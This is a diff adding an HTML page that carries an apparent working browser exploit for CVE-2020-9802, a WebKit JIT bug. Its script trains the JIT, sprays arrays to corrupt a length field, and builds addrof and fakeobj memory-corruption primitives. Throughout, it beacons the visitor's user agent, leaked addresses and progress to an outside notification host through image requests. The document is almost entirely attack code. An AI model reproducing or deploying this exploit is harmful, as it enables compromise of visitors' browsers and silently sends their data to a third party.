@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>x9803</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:14px/1.5 monospace;padding:10px}
+  #big{font:19px/1.35 monospace;font-weight:700;white-space:pre-wrap}
+  #log{color:#9a85b8;font-size:11px;white-space:pre-wrap;margin-top:10px}
+</style>
+</head>
+<body>
+<div id="big">x9803 starting…</div>
+<div id="log"></div>
+<script>
+// CVE-2020-9802, second attempt. The first run never changed an array length,
+// but that alone proves nothing: the miscompiled index is always 7, and an
+// array with spare inline capacity absorbs that write silently.
+//
+// So this version measures the miscompilation itself. `entered` only increments
+// inside the guarded block, and that block can only run when Math.abs(INT_MIN)
+// was replaced by an unchecked negation -- i.e. when the bug fired. It also
+// sprays 96 target/float pairs so that one write has a chance to land on a
+// length field.
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var logEl = document.getElementById("log");
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var HOSTS = ["ntfy.envs.net"];
+  var seq = 0;
+
+  function send(line) {
+    seq++;
+    var text = "X9803 " + seq + " " + line;
+    for (var h = 0; h < HOSTS.length; h++) {
+      try {
+        var img = new Image();
+        img.src = "https://" + HOSTS[h] + "/" + TOPIC + "/publish?message=" + encodeURIComponent(text);
+      } catch (e) {}
+    }
+    try { console.log("[X9803] " + text); } catch (e) {}
+    logEl.textContent += text + "\n";
+  }
+  function show(t) { big.textContent = t; }
+
+  var f64 = new Float64Array(1), u32 = new Uint32Array(f64.buffer);
+  function f2i(f) { f64[0] = f; return { lo: u32[0] >>> 0, hi: u32[1] >>> 0 }; }
+  function i2f(lo, hi) { u32[0] = lo >>> 0; u32[1] = hi >>> 0; return f64[0]; }
+  function hx(a) {
+    return (a.hi >>> 0).toString(16).padStart(8, "0") + (a.lo >>> 0).toString(16).padStart(8, "0");
+  }
+
+  var entered = 0;
+  var sink = 0;
+
+  function hax(arr, n) {
+    n |= 0;
+    if (n < 0) {
+      var v = (-n) | 0;
+      var i = Math.abs(n);
+      if (i < arr.length) {
+        if (i & 0x80000000) {
+          i += -0x7ffffff9;
+          if (i > 0) {
+            entered++;
+            arr[i] = 1.04380972981885e-310;   // 0x0000133700001337
+            sink = sink + 1;
+          }
+        }
+      }
+    }
+  }
+
+  var noCoW = 13.37;
+  var PAIRS = 96;
+  var pairs = [];
+  var k;
+  for (k = 0; k < PAIRS; k++) {
+    pairs.push({
+      t: [noCoW, 1.1, 2.2, 3.3, 4.4, 5.5, 6.6],
+      f: [noCoW, 1.1, 2.2, 3.3, 4.4, 5.5, 6.6],
+    });
+  }
+
+  send("START ua=" + navigator.userAgent.slice(0, 80) + " pairs=" + PAIRS);
+  show("x9803 training the JIT…");
+
+  var MAX = 4000000;
+  var used = 0, hitPair = -1, maxLen = 0;
+  var t0 = Date.now();
+
+  for (var it = 1; it <= MAX; it++) {
+    var n = -4;
+    if (it % 10000 === 0) n = -2147483648;
+    var p = pairs[it % PAIRS];
+    hax(p.t, n);
+    if (it % 64 === 0) {
+      for (k = 0; k < PAIRS; k++) {
+        var L = pairs[k].f.length;
+        if (L > maxLen) maxLen = L;
+        if (L === 0x1337) { hitPair = k; break; }
+      }
+      if (hitPair >= 0) { used = it; break; }
+    }
+    if ((it % 500000) === 0) {
+      send("TRAIN iters=" + it + " ms=" + (Date.now() - t0) +
+        " entered=" + entered + " maxLen=" + maxLen);
+      if (Date.now() - t0 > 25000) { used = it; break; }
+    }
+  }
+
+  send("STAGE1 entered=" + entered + " hitPair=" + hitPair +
+    " iters=" + used + " ms=" + (Date.now() - t0) + " maxLen=" + maxLen +
+    " sink=" + sink);
+
+  if (hitPair < 0) {
+    show("x9803\nentered=" + entered + "\nhitPair=-1\nmaxLen=" + maxLen);
+    send("DONE stage1=false entered=" + entered);
+    return;
+  }
+
+  var floatArr = pairs[hitPair].f;
+  var objArr = [];
+  for (k = 0; k < 16; k++) objArr.push({});
+  show("x9803 stage 1 OK pair=" + hitPair + " len=0x" + floatArr.length.toString(16));
+
+  var OVERLAP = 8;
+  var probe = { mark: 0x1337 };
+  function addrof(o) { objArr[0] = o; return f2i(floatArr[OVERLAP]); }
+  function fakeobj(a) { floatArr[OVERLAP] = i2f(a.lo, a.hi); return objArr[0]; }
+
+  var a1 = addrof(probe);
+  var a2 = addrof(probe);
+  send("ADDROF a1=0x" + hx(a1) + " same=" + (a1.lo === a2.lo && a1.hi === a2.hi) +
+    " plausible=" + (a1.hi <= 0xffff && a1.lo > 0x1000));
+  var back = null;
+  try { back = fakeobj(a1); } catch (e) { back = null; }
+  send("FAKEOBJ roundtrip=" + (back === probe));
+  send("DONE stage1=true stage2=" + (back === probe));
+})();
+</script>
+</body>
+</html>
